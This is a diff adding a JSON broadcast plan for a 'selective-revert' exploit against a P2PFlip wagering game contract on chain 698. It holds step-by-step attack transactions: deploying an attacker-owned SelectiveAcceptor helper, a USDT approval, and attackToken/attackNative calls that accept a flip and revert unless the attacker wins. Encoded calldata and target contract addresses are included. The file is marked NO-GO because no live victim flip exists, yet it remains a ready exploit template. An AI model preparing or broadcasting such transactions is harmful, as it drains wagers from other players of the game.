@@ -1,0 +1,51 @@
+{
+  "chainId": 698,
+  "name": "EX-153 P2PFlip selective-revert accept (NO-GO)",
+  "status": "NO-GO (no_go): activeFlipCount=0 at fresh block 190099567; nextFlipId=460 unchanged since pin; last flip #459 created 2025-07-08T14:17:29Z (534 days before fresh). No live victim flip exists. Example calldata only, do NOT broadcast.",
+  "from": "0x000000000000000000000000000000000000a11c",
+  "note": "Placeholder EOA 0x...a11c. Example assumes a hypothetical live active flip id 460. Regenerate via broadcast/run.sh after confirming activeFlipCount>0 and a live FLIP_ID. Unsigned: no keys/signatures. Deploy SelectiveAcceptor (broadcast/src/SelectiveAcceptor.sol) first or set HELPER_ADDRESS. Losing blocks revert the whole attack tx (only gas lost).",
+  "steps": [
+    {
+      "step": 0,
+      "description": "Deploy SelectiveAcceptor (owner=attacker) via forge script, or reuse HELPER_ADDRESS",
+      "to": null,
+      "value": "0",
+      "note": "contract creation; see broadcast/src/SelectiveAcceptor.sol",
+      "gas": "400000"
+    },
+    {
+      "step": 1,
+      "description": "Example ERC20 (USDT): USDT.approve(SelectiveAcceptor, 10,000,000)",
+      "to": "0xB6dc6C8b71e88642cEAD3be1025565A9eE74d1C6",
+      "value": "0",
+      "selector": "0x095ea7b3",
+      "data": "0x095ea7b3000000000000000000000000000000000000000000000000000000000000a11c0000000000000000000000000000000000000000000000000000000000989680",
+      "gas": "60000"
+    },
+    {
+      "step": 2,
+      "description": "SelectiveAcceptor.attackToken(flipId=460, USDT) \u2014 calls acceptFlip, reverts Lost() unless winner==helper, then withdraw and forward 2X-fee to owner",
+      "to": "0x000000000000000000000000000000000000a11c",
+      "value": "0",
+      "selector": "0x044baa4c",
+      "data": "0x044baa4c00000000000000000000000000000000000000000000000000000000000001cc000000000000000000000000b6dc6c8b71e88642cead3be1025565a9ee74d1c6",
+      "gas": "350000"
+    },
+    {
+      "step": 3,
+      "description": "Example native alternative: SelectiveAcceptor.attackNative{value=flip.amount}(flipId)",
+      "to": "0x000000000000000000000000000000000000a11c",
+      "value": "100000000000000000",
+      "selector": "0x9a3cd4ac",
+      "data": "0x9a3cd4ac00000000000000000000000000000000000000000000000000000000000001cc",
+      "gas": "350000"
+    }
+  ],
+  "addresses": {
+    "Game_proxy": "0xb71348d7035bC86bbb82471d2963789863E64b60",
+    "Implementation_v2": "0x035B9134c1e561c8436d6C940423D9618514c43D",
+    "USDT": "0xB6dc6C8b71e88642cEAD3be1025565A9eE74d1C6",
+    "MAT": "0x44a83a012B926853DFc1BBE2ec5BEf37126067e8",
+    "MSwap_USDT_WBNB_pair": "0xD79C8dCd2400c602CF1eC6a4371DEBEf1210C792"
+  }
+}
